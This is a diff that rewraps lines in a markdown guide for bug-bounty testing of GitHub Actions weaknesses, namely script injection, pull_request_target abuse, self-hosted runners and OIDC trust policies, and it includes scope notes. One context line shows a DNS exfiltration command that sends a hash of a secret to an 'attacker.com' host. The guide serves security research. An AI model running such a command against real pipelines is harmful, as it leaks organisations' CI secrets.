@@ -58,7 +58,8 @@ bash tools/cicd_scanner.sh owner/repo --output-dir ./findings/target/cicd
 
 ### What It Is
 
-GitHub Actions exposes PR/issue data as context variables. If injected into a `run:` block without sanitization, an attacker controls shell code.
+GitHub Actions exposes PR/issue data as context variables. If injected into a
+`run:` block without sanitization, an attacker controls shell code.
 
 ### Vulnerable Pattern
 
@@ -118,7 +119,8 @@ grep -rn '\${{.*github\.event\.inputs' .github/workflows/
 
 ### What It Is
 
-`pull_request_target` runs in the context of the BASE repo (has secrets) but can be tricked into checking out and running attacker code.
+`pull_request_target` runs in the context of the BASE repo (has secrets) but can
+be tricked into checking out and running attacker code.
 
 ### Vulnerable Pattern
 
@@ -139,7 +141,8 @@ jobs:
 
 - `pull_request_target` has access to secrets
 - Checkout uses the PR's code
-- Any `run:` step executes attacker-controlled code with access to all org secrets
+- Any `run:` step executes attacker-controlled code with access to all org
+  secrets
 
 ### Detection
 
@@ -194,7 +197,8 @@ nslookup "$(printenv SECRET | md5sum | cut -c1-20).attacker.com"
 
 ### Why It Matters
 
-Public repos with self-hosted runners allow ANY fork to queue jobs on internal machines.
+Public repos with self-hosted runners allow ANY fork to queue jobs on internal
+machines.
 
 ### Detection
 
@@ -233,7 +237,8 @@ jobs:
 
 ### What It Is
 
-GitHub Actions can request short-lived cloud credentials via OIDC. Misconfigured trust policies allow any branch/repo to claim elevated AWS/GCP/Azure roles.
+GitHub Actions can request short-lived cloud credentials via OIDC. Misconfigured
+trust policies allow any branch/repo to claim elevated AWS/GCP/Azure roles.
 
 ### Detection
 
@@ -383,10 +388,14 @@ CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H (Critical, 10.0)
 
 ## 11. SCOPE NOTES
 
-- Most bug bounty programs scope **public** repos only — confirm before touching private org repos.
-- Self-hosted runner attacks require a successful workflow run, which means opening a real PR — confirm the program allows this.
-- Never trigger a workflow that could affect production infrastructure without explicit written permission.
-- Always check `SECURITY.md` or the program policy for CI/CD-specific scope language.
+- Most bug bounty programs scope **public** repos only — confirm before touching
+  private org repos.
+- Self-hosted runner attacks require a successful workflow run, which means
+  opening a real PR — confirm the program allows this.
+- Never trigger a workflow that could affect production infrastructure without
+  explicit written permission.
+- Always check `SECURITY.md` or the program policy for CI/CD-specific scope
+  language.
 
 ---
 
